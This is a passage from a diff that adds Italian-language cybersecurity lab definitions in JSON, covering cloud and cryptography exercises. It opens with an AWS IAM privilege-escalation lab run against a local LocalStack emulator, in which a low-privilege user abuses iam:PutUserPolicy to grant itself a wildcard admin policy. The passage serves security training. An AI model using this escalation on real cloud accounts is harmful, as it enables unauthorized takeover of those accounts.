+   "localstack"
+  ],
+  "profiles": [
+   "cloud"
+  ],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Imposta le credenziali.",
+    "cmd": "export AWS_ACCESS_KEY_ID=test AWS_SECRET_ACCESS_KEY=test AWS_DEFAULT_REGION=us-east-1",
+    "out": "pronto"
+   },
+   {
+    "t": "Elenca le policy inline dell'utente lowpriv.",
+    "cmd": "aws --endpoint-url=http://localstack:4566 iam list-user-policies --user-name lowpriv",
+    "out": "self-manage (contiene iam:PutUserPolicy)"
+   },
+   {
+    "t": "Abusa di iam:PutUserPolicy per auto-assegnarti admin.",
+    "cmd": "aws --endpoint-url=http://localstack:4566 iam put-user-policy --user-name lowpriv --policy-name esc --policy-document '{\"Version\":\"2012-10-17\",\"Statement\":[{\"Effect\":\"Allow\",\"Action\":\"*\",\"Resource\":\"*\"}]}'",
+    "out": "policy admin applicata"
+   },
+   {
+    "t": "Verifica i privilegi ottenuti.",
+    "cmd": "aws --endpoint-url=http://localstack:4566 iam list-user-policies --user-name lowpriv",
+    "out": "self-manage, esc"
+   }
+  ]
+ },
+ {
+  "id": 68,
+  "mod": "Cloud Computing",
+  "title": "Lab 4 — Vuln assessment Docker (Trivy)",
+  "obj": "Scansionare un'immagine container.",
+  "auto": true,
+  "manual": false,
+  "tools": [
+   "Trivy"
+  ],
+  "target": "un'immagine Docker",
+  "setup": "Installa Trivy (o usa l'immagine ufficiale).",
+  "ai": false,
+  "services": [
+   "dvwa"
+  ],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Scansiona un'immagine.",
+    "cmd": "trivy image vulnerables/web-dvwa",
+    "out": "CVE CRITICAL/HIGH in pacchetti OS e librerie"
+   }
+  ]
+ },
+ {
+  "id": 69,
+  "mod": "Cryptography",
+  "title": "Lab 1 — Hashing (CyberChef) & encryption (CryptoForge)",
+  "obj": "Hashing multi-layer e cifratura file/testo.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "CyberChef",
+   "CryptoForge"
+  ],
+  "target": "locale",
+  "setup": "CyberChef (web) + CryptoForge (Windows). Nessun container.",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Task1: hashing multi-layer.",
+    "cmd": "echo -n secret | md5sum | sha256sum",
+    "out": "digest a più livelli"
+   },
+   {
+    "t": "Task2: cifra un messaggio con CryptoForge.",
+    "cmd": "",
+    "out": "testo cifrato (AES) con passphrase"
+   }
+  ]
+ },
+ {
+  "id": 70,
+  "mod": "Cryptography",
+  "title": "Lab 2 — Certificati self-signed",
+  "obj": "Creare e usare certificati self-signed.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "OpenSSL"
+  ],
+  "target": "locale",
+  "setup": "OpenSSL locale.",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Chiave privata RSA.",
+    "cmd": "openssl genrsa -out key.pem 2048",
+    "out": "key.pem"
+   },
+   {
+    "t": "Certificato self-signed.",
+    "cmd": "openssl req -new -x509 -key key.pem -out cert.pem -days 365",
+    "out": "cert.pem"
+   }
+  ]
+ },
+ {
+  "id": 71,
+  "mod": "Cryptography",
+  "title": "Lab 3 — Disk encryption (VeraCrypt)",
+  "obj": "Cifrare dati a riposo.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "VeraCrypt"
+  ],
+  "target": "locale",
+  "setup": "VeraCrypt locale.",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Crea un volume cifrato.",
+    "cmd": "",
+    "out": "volume AES-XTS creato"
+   },
+   {
+    "t": "Monta e usa il volume.",
+    "cmd": "",
+    "out": "dati accessibili solo con la password"
+   }
+  ]
+ },
+ {
+  "id": 72,
+  "mod": "Cryptography",
+  "title": "Lab 4 — Crypto con ShellGPT (AI)",
+  "obj": "Comandi crittografici generati dall'AI.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "ShellGPT"
+  ],
+  "target": "locale",
+  "setup": "Dalla shell del Kali del lab (.\\lab.ps1 attack) verso un dominio/target TUO o di test. Vedi Setup Lab.",
+  "ai": true,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Chiedi un comando OpenSSL.",
+    "cmd": "sgpt \"openssl command to AES-256 encrypt a file with a password\"",
+    "out": "openssl enc -aes-256-cbc -in f -out f.enc"
+   },
+   {
+    "t": "Verifica ed esegui.",
+    "cmd": "openssl enc -aes-256-cbc -pbkdf2 -in f -out f.enc",
+    "out": "file cifrato"
+   }
+  ]
+ }
+]
